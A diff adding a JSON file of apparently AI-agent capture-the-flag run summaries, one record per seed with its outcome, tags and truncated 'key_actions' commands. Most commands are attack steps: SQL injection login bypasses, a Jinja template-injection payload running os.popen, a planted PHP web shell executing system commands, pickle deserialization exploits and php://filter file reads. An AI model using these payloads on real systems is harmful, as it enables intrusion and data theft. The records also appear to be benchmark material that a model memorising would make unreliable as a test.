@@ -1,0 +1,794 @@
+[
+  {
+    "unique_code": "seed_win_01",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "docker",
+      "format",
+      "git",
+      "php"
+    ],
+    "notes": [],
+    "key_actions": [
+      "for p in \"admin'\" \"admin\\\" OR 1=1--\" \"admin' OR '1'='1\" \"admin'-- -\" \"admin' #\" \"admin' OR 1=1#\" \"admin' UNION",
+      "rm -f /tmp/cj.txt; echo \"=== login with admin'-- - ===\"; curl -s -i -c /tmp/cj.txt -X POST http://<TARGET>/ --",
+      "echo \"=== dashboard ===\"; curl -s -i -b /tmp/cj.txt http://<TARGET>/dashboard.php --max-time 15; echo; echo \"="
+    ]
+  },
+  {
+    "unique_code": "seed_win_02",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "cookie",
+      "docker",
+      "format",
+      "php",
+      "session",
+      "upload"
+    ],
+    "notes": [],
+    "key_actions": [
+      "B=http://<TARGET> for p in report.php visit.php bot.php admin.php submit.php health; do echo \"===== GET /$p ==",
+      "B=http://<TARGET> echo \"index.php size:\"; curl -s \"$B/index.php\" | wc -c echo \"--- fuzz .php files (report tho",
+      "B=http://<TARGET> echo \"=== q values: look for rendered flag-box div or flag{ ===\" for q in 'flag' 'admin' 'fl"
+    ]
+  },
+  {
+    "unique_code": "seed_win_03",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "base64",
+      "docker",
+      "format"
+    ],
+    "notes": [],
+    "key_actions": [
+      "echo \"=== echo * ===\"; curl -s -X POST --data-urlencode \"cmd=echo *\" http://<TARGET>/ | sed -n '/output/,/\\/ht",
+      "for c in 'echo /challenge/*' 'echo /root/*' 'echo /home/*' 'echo /challenge/.*' 'echo /var/www/html/*' 'echo /",
+      "for c in 'nl /challenge/flag1.txt' 'od -c /challenge/flag1.txt' 'base64 /challenge/flag1.txt' 'tac /challenge/"
+    ]
+  },
+  {
+    "unique_code": "seed_win_04",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "docker",
+      "format",
+      "php",
+      "sqli"
+    ],
+    "notes": [],
+    "key_actions": [
+      "for pl in \"admin'\" \"admin'--\" \"admin'#\" \"admin' OR '1'='1\" \"admin' or 1=1--\" \"1 UNION SELECT 1\" \"admin/**/or/*",
+      "echo \"=== admin'-- follow redirect ===\"; curl -s -i --max-time 6 -c /tmp/cj2.txt -d \"username=admin'--&passwor",
+      "curl -s --max-time 6 -b /tmp/cj2.txt http://<TARGET>/dashboard.php | grep -oE 'flag\\{[^}]+\\}'"
+    ]
+  },
+  {
+    "unique_code": "seed_win_05",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "cookie",
+      "docker",
+      "format",
+      "php",
+      "sql"
+    ],
+    "notes": [],
+    "key_actions": [
+      "echo \"=== admin'-- - ===\"; curl -s -d \"username=admin'-- -&password=x\" http://<TARGET>/ -o /tmp/r3.html -w \"%{",
+      "rm -f /tmp/c.txt; curl -s -i -c /tmp/c.txt -d \"username=admin'-- -&password=x\" http://<TARGET>/ | head -30; ec",
+      "curl -s -i -b /tmp/c.txt http://<TARGET>/dashboard.php | sed -n '1,120p'"
+    ]
+  },
+  {
+    "unique_code": "seed_win_06",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "format",
+      "php",
+      "sql"
+    ],
+    "notes": [],
+    "key_actions": [
+      "echo \"=== sql quote username ===\"; curl -s -X POST http://<TARGET>/ -d \"username=admin'&password=admin\" | grep",
+      "echo \"=== or 1=1 full status ===\"; curl -s -i -X POST http://<TARGET>/ --data-urlencode \"username=admin' OR '1",
+      "rm -f /tmp/cj; curl -s -c /tmp/cj -i -X POST http://<TARGET>/ --data-urlencode \"username=admin' OR '1'='1\" --d"
+    ]
+  },
+  {
+    "unique_code": "seed_win_07",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "docker",
+      "format",
+      "zip"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /home/ctfplayer/ctf_files; cat > /tmp/exploit.py <<'PYEOF' o = print.__self__.__dict__ os_mod = o['__import",
+      "cd /home/ctfplayer/ctf_files; cat > /tmp/exploit.py <<'PYEOF' o = print.__self__.__dict__ os_mod = o['__import",
+      "cd /home/ctfplayer/ctf_files; cat > /tmp/exploit.py <<'PYEOF' o = print.__self__.__dict__ op = o['open'] print"
+    ]
+  },
+  {
+    "unique_code": "seed_win_08",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "base64",
+      "docker",
+      "format",
+      "hash",
+      "pickle"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /home/ctfplayer && cat > idx.py << 'EOF' import base64, requests, re, json URL=\"http://<TARGET>/\" def G(mod",
+      "cd /home/ctfplayer && cat > exploit.py << 'EOF' import base64, requests, json URL=\"http://<TARGET>/\" def G(mod",
+      "cd /home/ctfplayer && sed -i 's#cmd = .*#cmd = \"cat /challenge/flag1.txt\"#' exploit.py && python3 exploit.py"
+    ]
+  },
+  {
+    "unique_code": "seed_win_09",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "docker",
+      "format"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /home/ctfplayer/ctf_files echo \"=== process info ===\" curl -s -X POST http://<TARGET>/ -H 'Content-Type: ap",
+      "cd /home/ctfplayer/ctf_files echo \"=== /challenge ===\" curl -s -X POST http://<TARGET>/ -H 'Content-Type: appl",
+      "cd /home/ctfplayer/ctf_files curl -s -X POST http://<TARGET>/ -H 'Content-Type: application/json' -d '{\"code\":"
+    ]
+  },
+  {
+    "unique_code": "seed_win_10",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "docker",
+      "format",
+      "node"
+    ],
+    "notes": [],
+    "key_actions": [
+      "python3 /tmp/send.py << 'EOF' const err = new Error(); err.name = { toString: new Proxy(() => \"\", { apply(targ",
+      "python3 /tmp/send.py << 'EOF' const err = new Error(); err.name = { toString: new Proxy(() => \"\", { apply(targ",
+      "python3 /tmp/send.py << 'EOF' const err = new Error(); err.name = { toString: new Proxy(() => \"\", { apply(targ"
+    ]
+  },
+  {
+    "unique_code": "seed_win_11",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "docker",
+      "format",
+      "shellcode",
+      "xor"
+    ],
+    "notes": [],
+    "key_actions": [
+      "test_payload() { echo \"=== $1 ===\" curl -s -X POST http://<TARGET>/ -H 'Content-Type: application/json' -d \"{\\",
+      "test_payload() { echo \"=== $1 ===\" curl -s -X POST http://<TARGET>/ -H 'Content-Type: application/json' -d \"{\\",
+      "test_payload() { echo \"=== $1 ===\" curl -s -X POST http://<TARGET>/ -H 'Content-Type: application/json' -d \"{\\"
+    ]
+  },
+  {
+    "unique_code": "seed_win_12",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "base64",
+      "dns",
+      "format",
+      "session"
+    ],
+    "notes": [],
+    "key_actions": [
+      "echo \"=== 2-byte chunk stripped (MFRA) ===\" curl -s -X POST http://<TARGET>/dns -H 'Content-Type: application/",
+      "cd /tmp cat > exfil.py <<'EOF' import json, base64, urllib.request BASE=\"http://<TARGET>\" def http(url, data=N",
+      "cd /tmp && sed -i 's|td=http(\"/target-data\")|td=http(BASE+\"/target-data\")|' exfil.py && python3 exfil.py"
+    ]
+  },
+  {
+    "unique_code": "seed_win_13",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "base64",
+      "cookie",
+      "format",
+      "pickle",
+      "session",
+      "upload"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /tmp; cat cj.txt; echo \"---\"; SESS=$(grep session cj.txt | awk '{print $7}'); echo \"SESS=$SESS\"; PAY=$(pyth",
+      "cd /tmp; SESS=$(grep -w session cj.txt | awk '{print $7}'); run(){ python3 - \"$1\" <<'EOF' import pickle, base6",
+      "cd /tmp; SESS=$(grep -w session cj.txt | awk '{print $7}'); run(){ python3 - \"$1\" <<'EOF' import pickle, base6"
+    ]
+  },
+  {
+    "unique_code": "seed_pitfall_01",
+    "solved": false,
+    "exit_reason": "planner_rounds",
+    "tags": [
+      "docker",
+      "format",
+      "git",
+      "oauth",
+      "php",
+      "session",
+      "sqlite",
+      "upload"
+    ],
+    "notes": [],
+    "key_actions": [
+      "curl -sS -i http://<TARGET>/ --max-time 20",
+      "cd /tmp && curl -sS -c cookies.txt http://<TARGET>/login --max-time 20; echo \"=== HEADERS ===\"; curl",
+      "for p in / /login /login/ /register /register/ /dashboard /report /api /robots.txt /static/ /assets ",
+      "for p in /dashboard /assets /admin; do echo \"== $p\"; curl -sS -i http://<TARGET>$p --max-time 10 | h"
+    ]
+  },
+  {
+    "unique_code": "seed_win_14",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "docker",
+      "format",
+      "jpg",
+      "php",
+      "png",
+      "upload"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /tmp; q(){ curl -s --get --data-urlencode \"c=$1\" \"http://<TARGET>/uploads/x.jpg\"; } echo \"=== config.php ==",
+      "cd /tmp; q(){ curl -s --get --data-urlencode \"c=$1\" \"http://<TARGET>/uploads/x.jpg\"; } echo \"=== dashboard.php",
+      "cd /tmp; q(){ curl -s --get --data-urlencode \"c=$1\" \"http://<TARGET>/uploads/x.jpg\"; } echo \"=== ls / ===\"; q "
+    ]
+  },
+  {
+    "unique_code": "seed_pitfall_02",
+    "solved": false,
+    "exit_reason": "planner_rounds",
+    "tags": [
+      "format",
+      "php"
+    ],
+    "notes": [],
+    "key_actions": [
+      "ls -la /home/ctfplayer/ctf_files/ 2>/dev/null; echo \"---\"; curl -s -i http://<TARGET> | head -100",
+      "cd /tmp; curl -s http://<TARGET>/login.php -o login.html; echo \"=== login.html ===\"; cat login.html;",
+      "cd /tmp; rm -f cj.txt; curl -s -c cj.txt -b cj.txt -i -X POST http://<TARGET>/login.php -d \"username",
+      "cd /tmp; curl -s -b cj.txt http://<TARGET>/dashboard.php > dash.html; echo \"=== grep api/approve/adm"
+    ]
+  },
+  {
+    "unique_code": "seed_win_15",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "base64",
+      "format",
+      "jpg",
+      "php",
+      "upload",
+      "xxe"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /tmp for f in index.php api.php includes/config.php includes/auth.php includes/functions.php includes/xxe_w",
+      "cd /tmp echo \"===== environ =====\"; ./rf.sh \"php://filter/convert.base64-encode/resource=/proc/self/environ\" |",
+      "cd /tmp echo \"===== /challenge/flag.txt =====\"; ./rf.sh \"php://filter/convert.base64-encode/resource=/challeng"
+    ]
+  },
+  {
+    "unique_code": "seed_win_16",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "docker",
+      "format",
+      "jpg",
+      "php"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /tmp; cp r.txt r.jpg; echo \"=== create ===\"; curl -s -b cj.txt -X POST http://<TARGET>/api/create_ticket.ph",
+      "cd /tmp; echo \"=== get_ticket ===\"; curl -s -b cj.txt \"http://<TARGET>/api/get_ticket.php?id=2\"; echo; echo \"=",
+      "cd /tmp; echo \"=== download flag ===\"; curl -s -b cj.txt \"http://<TARGET>/download.php?id=2\"; echo"
+    ]
+  },
+  {
+    "unique_code": "seed_win_17",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "docker",
+      "format",
+      "php"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /tmp python3 - <<'PY' import sqlite3 db=sqlite3.connect('dump.txt') c=db.cursor() print(\"TABLES:\", c.execut",
+      "cd /tmp inj() { curl -s -b cj.txt -X POST 'http://<TARGET>/api.php?action=export' --form-string \"report_id=7\" ",
+      "cd /tmp inj() { curl -s -b cj.txt -X POST 'http://<TARGET>/api.php?action=export' --form-string \"report_id=7\" "
+    ]
+  },
+  {
+    "unique_code": "seed_win_18",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "format",
+      "rce",
+      "ssti"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /tmp && curl -s -b admin.txt \"http://<TARGET>/admin\" --data-urlencode \"notice_html_blob={{7*7}}\" --max-time",
+      "cd /tmp && P=\"{{ config.__class__.__init__.__globals__['os'].popen('id; ls -la /; cat /flag* 2>/dev/null; env'",
+      "cd /tmp && P=\"{{ config.__class__.__init__.__globals__['os'].popen('cat /challenge/flag.txt; ls -la /challenge"
+    ]
+  },
+  {
+    "unique_code": "seed_win_19",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "cookie",
+      "docker",
+      "format"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /home/ctfplayer read_file () { local target=\"$1\" rm -f /tmp/cj.txt curl -s -c /tmp/cj.txt -H 'Cookie: user=",
+      "cd /home/ctfplayer read_file () { local target=\"$1\" rm -f /tmp/cj.txt curl -s -c /tmp/cj.txt -H 'Cookie: user=",
+      "cd /home/ctfplayer rm -f /tmp/cj.txt curl -s -c /tmp/cj.txt -H 'Cookie: user=\"adm\\073n\"' http://<TARGET>/login"
+    ]
+  },
+  {
+    "unique_code": "seed_win_20",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "format",
+      "ssrf"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /tmp && python3 - <<'EOF' import requests,time,urllib.parse B='http://<TARGET>/api/import' def ssrf(u,t=25)",
+      "cd /tmp && python3 - <<'EOF' import requests,time,urllib.parse B='http://<TARGET>/api/import' def run(cmd,t=25",
+      "cd /tmp && python3 - <<'EOF' import requests,time,urllib.parse B='http://<TARGET>/api/import' def run(cmd,t=25"
+    ]
+  },
+  {
+    "unique_code": "seed_win_21",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "format",
+      "php",
+      "upload"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /tmp && python3 gen.py '<? $a=$_GET[0];$a($_GET[1]);?>' '/var/www/html/sh.php' > chain.tpl && echo \"PAYLOAD",
+      "echo \"=== id ===\"; curl -s \"http://<TARGET>/sh.php?0=system&1=id\" --max-time 15 echo; echo \"=== pwd/ls / ===\";",
+      "echo \"=== cat /challenge/flag.txt ===\"; curl -s \"http://<TARGET>/sh.php?0=system&1=cat+/challenge/flag.txt\" --"
+    ]
+  },
+  {
+    "unique_code": "seed_pitfall_03",
+    "solved": false,
+    "exit_reason": "timeout",
+    "tags": [
+      "cookie",
+      "format",
+      "session",
+      "ssrf"
+    ],
+    "notes": [],
+    "key_actions": [
+      "curl -s -i http://<TARGET>/ 2>&1 | head -100",
+      "cd /tmp && curl -s -i -c cookies.txt -b cookies.txt -X POST http://<TARGET>/login -d \"username=admin",
+      "cd /tmp && curl -s -i -b cookies.txt -X POST http://<TARGET>/probe -d \"target_url=http://internal-ap",
+      "cd /tmp && for u in \"http://internal-api:5000/debug/config\" \"http://localhost:5000/debug/config\" \"ht"
+    ]
+  },
+  {
+    "unique_code": "seed_win_22",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "format",
+      "php",
+      "sql",
+      "sqli"
+    ],
+    "notes": [],
+    "key_actions": [
+      "enc=$(python3 -c \"import urllib.parse;print(urllib.parse.quote(\\\"' UNION SELECT 1,2,name FROM sqlite_master-- ",
+      "enc=$(python3 -c \"import urllib.parse;print(urllib.parse.quote(\\\"' UNION SELECT 1,2,sql FROM sqlite_master WHE",
+      "enc=$(python3 -c \"import urllib.parse;print(urllib.parse.quote(\\\"' UNION SELECT 1,name,value FROM config-- -\\\""
+    ]
+  },
+  {
+    "unique_code": "seed_pitfall_04",
+    "solved": false,
+    "exit_reason": "planner_rounds",
+    "tags": [
+      "cookie",
+      "docker",
+      "format",
+      "git",
+      "nginx",
+      "node",
+      "php",
+      "zip"
+    ],
+    "notes": [],
+    "key_actions": [
+      "ls -la /home/ctfplayer/ctf_files/ 2>/dev/null; echo \"---\"; curl -s -i http://<TARGET>/ --max-time 20",
+      "cd /tmp; echo \"=== login.js ===\"; curl -s http://<TARGET>/js/login.js --max-time 15; echo; echo \"===",
+      "cd /tmp; curl -s http://<TARGET>/control.php -o control.html --max-time 15; wc -l control.html; echo",
+      "cd /tmp; echo \"=== control.php with auth ===\"; curl -s -b cookies.txt http://<TARGET>/control.php -o"
+    ]
+  },
+  {
+    "unique_code": "seed_win_23",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "format",
+      "pdf",
+      "php",
+      "png",
+      "upload"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /tmp; ls -la /home/ctfplayer/ctf_files 2>/dev/null; echo \"---\"; printf '\\x89PNG\\r\\n\\x1a\\n' > t.png; curl -s",
+      "cd /tmp; python3 -c \" from PIL import Image img = Image.new('RGB',(10,10),(255,0,0)) img.save('real.png') prin",
+      "cd /tmp # Test appending various secondary signatures to a real PNG cp real.png test_pdf.png; printf '%%PDF-1."
+    ]
+  },
+  {
+    "unique_code": "seed_pitfall_05",
+    "solved": false,
+    "exit_reason": "planner_rounds",
+    "tags": [
+      "docker",
+      "format"
+    ],
+    "notes": [],
+    "key_actions": [
+      "ls -la /home/ctfplayer/ctf_files 2>/dev/null; echo \"---\"; curl -s -i http://<TARGET> | head -100",
+      "cd /home/ctfplayer/ctf_files; curl -s -i -X POST http://<TARGET>/check -H 'Content-Type: application",
+      "cd /home/ctfplayer/ctf_files; cat > /tmp/c1.json <<'EOF' {\"code\":\"import ctypes\\nimport ctypes.winty",
+      "cd /home/ctfplayer/ctf_files; cat > /tmp/c2.json <<'EOF' {\"code\":\"import os\\nimport sys\\n\\nCONFIG = "
+    ]
+  },
+  {
+    "unique_code": "seed_pitfall_06",
+    "solved": false,
+    "exit_reason": "timeout",
+    "tags": [
+      "docker",
+      "format",
+      "ftp",
+      "php",
+      "ssh"
+    ],
+    "notes": [],
+    "key_actions": [
+      "ls -la /home/ctfplayer/ctf_files/ 2>/dev/null; echo \"---\"; curl -s -i http://<TARGET>/ | head -100",
+      "for p in about.php news.php services.php contact.php robots.txt sitemap.xml admin login admin.php fl",
+      "echo \"=== robots.txt ===\"; curl -s http://<TARGET>/robots.txt; echo; echo \"=== sitemap.xml ===\"; cur",
+      "for p in backup/ portal/ uploads/ backup portal uploads; do echo \"=== $p ===\"; curl -s -o /dev/null "
+    ]
+  },
+  {
+    "unique_code": "seed_pitfall_07",
+    "solved": false,
+    "exit_reason": "planner_rounds",
+    "tags": [
+      "format",
+      "git",
+      "php",
+      "png",
+      "sql",
+      "ssh",
+      "tar",
+      "upload",
+      "zip"
+    ],
+    "notes": [],
+    "key_actions": [
+      "ls -la /home/ctfplayer/ctf_files/ 2>/dev/null; echo \"---\"; curl -s -i http://<TARGET>/ 2>&1 | head -",
+      "for p in robots.txt sitemap.xml admin login .git/config backup.zip www.zip config.php flag.txt; do e",
+      "echo \"=== robots ===\"; curl -s http://<TARGET>/robots.txt | head -40; echo \"=== admin ===\"; curl -s ",
+      "echo \"=== /admin/ ===\"; curl -s -i http://<TARGET>/admin/ | head -40; echo; echo \"=== headers index "
+    ]
+  },
+  {
+    "unique_code": "seed_pitfall_08",
+    "solved": false,
+    "exit_reason": "planner_rounds",
+    "tags": [
+      "base64",
+      "cookie",
+      "docker",
+      "format",
+      "mariadb",
+      "mysql",
+      "perl",
+      "php",
+      "png",
+      "redis",
+      "session",
+      "sqlite"
+    ],
+    "notes": [],
+    "key_actions": [
+      "curl -s -i http://<TARGET>/ | head -50",
+      "echo \"=== about.php ===\"; curl -s http://<TARGET>/about.php | head -60; echo \"=== news.php ===\"; cur",
+      "echo \"=== admin/login.php ===\"; curl -s http://<TARGET>/admin/login.php; echo \"=== robots.txt ===\"; ",
+      "echo \"=== try SQLi login ===\"; curl -s -i -c /tmp/c1.txt -d \"username=admin' or '1'='1' -- -&passwor"
+    ]
+  },
+  {
+    "unique_code": "seed_pitfall_09",
+    "solved": false,
+    "exit_reason": "planner_rounds",
+    "tags": [
+      "base64",
+      "cookie",
+      "docker",
+      "format",
+      "jwt",
+      "session",
+      "traversal",
+      "yaml"
+    ],
+    "notes": [],
+    "key_actions": [
+      "ls -la /home/ctfplayer/ctf_files/ 2>/dev/null; echo \"---\"; curl -s -m 15 -i http://<TARGET>/ | head ",
+      "echo \"=== ping ===\"; ping -c 2 -W 3 <TARGET> 2>&1 | tail -5; echo \"=== port 10086 ===\"; (echo > /dev",
+      "echo \"=== curl verbose ===\"; curl -s -m 15 -v http://<TARGET>/ 2>&1 | head -40; echo \"=== ssh banner",
+      "which nmap nc curl ssh 2>&1; echo \"=== scan common ports ===\"; for p in 22 80 443 10086 8080 8443 88"
+    ]
+  },
+  {
+    "unique_code": "seed_pitfall_10",
+    "solved": false,
+    "exit_reason": "timeout",
+    "tags": [
+      "base64",
+      "docker",
+      "format",
+      "java",
+      "pwn"
+    ],
+    "notes": [],
+    "key_actions": [
+      "echo \"=== Port 8080 ===\"; curl -s -i --max-time 10 http://<TARGET>/ | head -50; echo; echo \"=== Port",
+      "echo \"=== 8080 verbose ===\"; curl -sv --max-time 10 http://<TARGET>/ 2>&1 | head -40; echo; echo \"==",
+      "for i in 1 2 3; do echo \"--- attempt $i 8080 ---\"; curl -s -i --max-time 8 http://<TARGET>/ 2>&1 | h",
+      "echo \"=== nc 5005 test ===\"; timeout 8 bash -c 'exec 3<>/dev/tcp/<TARGET>/5005; printf \"GET / HTTP/1"
+    ]
+  },
+  {
+    "unique_code": "seed_win_24",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "docker",
+      "format",
+      "java",
+      "rce",
+      "traversal"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /home/ctfplayer echo \"=== id ===\"; python3 rce.py \"id; pwd; hostname\" echo \"=== ls / ===\"; python3 rce.py \"",
+      "cd /home/ctfplayer echo \"=== ls /challenge ===\"; python3 rce.py \"ls -la /challenge; echo ---; find /challenge ",
+      "cd /home/ctfplayer python3 rce.py \"cat /challenge/flag.txt\" echo \"=== hexdump ===\"; python3 rce.py \"xxd /chall"
+    ]
+  },
+  {
+    "unique_code": "seed_win_25",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "docker",
+      "format",
+      "rce",
+      "traversal"
+    ],
+    "notes": [],
+    "key_actions": [
+      "B=http://<TARGET>/api/v1/validate/code echo \"=== timing test: default arg sleep ===\" timeout 20 curl -s -m 18 ",
+      "cd /tmp && echo \"=== id ===\" && python3 rce.py \"id; hostname; whoami\" echo; echo \"=== flag hunt ===\" && python",
+      "cd /tmp && python3 rce.py \"cat /challenge/flag.txt; echo; ls -la /challenge\""
+    ]
+  },
+  {
+    "unique_code": "seed_pitfall_11",
+    "solved": false,
+    "exit_reason": "planner_rounds",
+    "tags": [
+      "docker",
+      "format",
+      "ruby"
+    ],
+    "notes": [],
+    "key_actions": [
+      "curl -s -i http://<TARGET>/ | head -50; echo \"---\"; ls -la /home/ctfplayer/ctf_files 2>/dev/null",
+      "curl -sk -i https://<TARGET>/ | head -80; echo \"===\"; curl -s -i http://<TARGET>/ -m 10 2>&1 | head ",
+      "curl -sv http://<TARGET>/ -m 10 2>&1 | head -40; echo \"===\"; nc -zv -w 5 <TARGET> 8443 2>&1; echo \"=",
+      "ip a 2>/dev/null; echo \"===\"; ip route 2>/dev/null; echo \"===\"; ping -c 2 -W 2 <TARGET> 2>&1 | head;"
+    ]
+  },
+  {
+    "unique_code": "seed_win_26",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "format",
+      "jpg",
+      "png",
+      "yaml"
+    ],
+    "notes": [],
+    "key_actions": [
+      "echo \"=== README.txt ===\"; curl -s http://<TARGET>/company-assets/README.txt; echo; echo \"=== logo ===\"; curl ",
+      "echo \"=== secret-data/ ===\"; curl -s -i http://<TARGET>/secret-data/ 2>&1 | head -80",
+      "echo \"=== flag.txt ===\"; curl -s -i http://<TARGET>/secret-data/flag.txt; echo; echo \"=== api-keys ===\"; curl "
+    ]
+  },
+  {
+    "unique_code": "seed_win_27",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "base64",
+      "docker",
+      "format",
+      "oauth"
+    ],
+    "notes": [],
+    "key_actions": [
+      "for u in /api/ /robots.txt /openapi.json /swagger.json /api/blob /api/blob-leak/aad-tenant-config.json /api/bl",
+      "echo \"--- token no body ---\"; curl -s -i -X POST http://<TARGET>/corp-aad-7f3a2b1c/oauth2/v2.0/token; echo; ec",
+      "python3 - <<'EOF' import base64,json p=\"eyJhdWQiOiAiYTFiMmMzZDQtZTVmNi03ODkwLWFiY2QtZWYxMjM0NTY3ODkwIiwgImlzcy"
+    ]
+  },
+  {
+    "unique_code": "seed_win_28",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "base64",
+      "docker",
+      "format",
+      "jwt"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /tmp && TOKEN=\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJoYWNrZXI5OSIsInVpZCI6MSwicm9sZSI6InVzZXIiLCJ",
+      "cd /tmp && TOKEN=\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJoYWNrZXI5OSIsInVpZCI6MSwicm9sZSI6InVzZXIiLCJ",
+      "cd /tmp && TOKEN=\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJoYWNrZXI5OSIsInVpZCI6MSwicm9sZSI6InVzZXIiLCJ"
+    ]
+  },
+  {
+    "unique_code": "seed_win_29",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "format",
+      "session"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /home/ctfplayer/ctf_files python3 - <<'EOF' import socket, time s=socket.create_connection((\"<TARGET>\",9011",
+      "cd /home/ctfplayer/ctf_files python3 - <<'EOF' import socket, time def run(cmds): s=socket.create_connection((",
+      "cd /home/ctfplayer/ctf_files python3 - <<'EOF' import socket, time, re s=socket.create_connection((\"<TARGET>\","
+    ]
+  },
+  {
+    "unique_code": "seed_pitfall_12",
+    "solved": false,
+    "exit_reason": "timeout",
+    "tags": [
+      "format",
+      "gdb"
+    ],
+    "notes": [],
+    "key_actions": [
+      "ls -la /home/ctfplayer/ctf_files/ 2>/dev/null; echo \"---\"; file /home/ctfplayer/ctf_files/* 2>/dev/n",
+      "curl -s -i http://<TARGET>/ 2>&1 | head -100",
+      "cd /home/ctfplayer/ctf_files && curl -s -o validator http://<TARGET>/download && ls -la && file vali",
+      "cd /home/ctfplayer/ctf_files && chmod +x validator && echo \"=== STRINGS (interesting) ===\" && string"
+    ]
+  },
+  {
+    "unique_code": "seed_win_30",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "format",
+      "hash",
+      "xor",
+      "zip"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /tmp && cat > dec.py <<'EOF' pw = b\"Tiandun2024!\" # djb2-xor hash h = 0x1505 for c in pw: h = ((h*33) & 0xf",
+      "cd /tmp && objdump -D -b binary -m i386:x86-64 -M intel routine.bin | sed -n '7,60p'",
+      "cd /tmp && python3 -c \" data=bytes([0xe3,0xe9,0xe4,0xe2,0xde,0xd0,0xcb,0xd5,0x91,0xc6,0xce,0xfa,0xd1,0xcd,0x96"
+    ]
+  },
+  {
+    "unique_code": "seed_win_31",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "format",
+      "xor"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /home/ctfplayer/ctf_files && python3 -c \" data=open('validator','rb').read() key=0x37 cmd=bytearray() cmd.a",
+      "cd /home/ctfplayer/ctf_files && python3 -c \" data=open('validator','rb').read() for a in [0x2321,0x2328,0x232e",
+      "cd /home/ctfplayer/ctf_files && python3 -c \" DAT321=[0x6f,0xa3,0x11,0xce,0x74,0x2d] DAT328=[0x4d,0x9c,0x27,0xe"
+    ]
+  },
+  {
+    "unique_code": "seed_win_32",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "docker",
+      "format",
+      "gdb",
+      "golang"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /home/ctfplayer/ctf_files; echo \"=== string at 0x4b5868 ===\"; python3 -c \" data=open('validator','rb').read",
+      "cd /home/ctfplayer/ctf_files; python3 - <<'EOF' import struct d=open('validator','rb').read() def ro(v): retur",
+      "cd /home/ctfplayer/ctf_files; cat > /tmp/g.gdb <<'EOF' set pagination off break *0x47d33f run GOLANG-2024-KEY "
+    ]
+  },
+  {
+    "unique_code": "seed_win_33",
+    "solved": true,
+    "exit_reason": "solved",
+    "tags": [
+      "docker",
+      "format",
+      "xor"
+    ],
+    "notes": [],
+    "key_actions": [
+      "cd /home/ctfplayer/ctf_files && curl -s http://<TARGET>/ | sed -n '60,140p'",
+      "cd /home/ctfplayer/ctf_files && gcc -O2 -o solve solve.c && time ./solve",
+      "cd /home/ctfplayer/ctf_files && echo \"=== local run ===\" && ./validator 'l+.(Y'; echo \"rc=$?\"; echo \"=== serve"
+    ]
+  }
+]
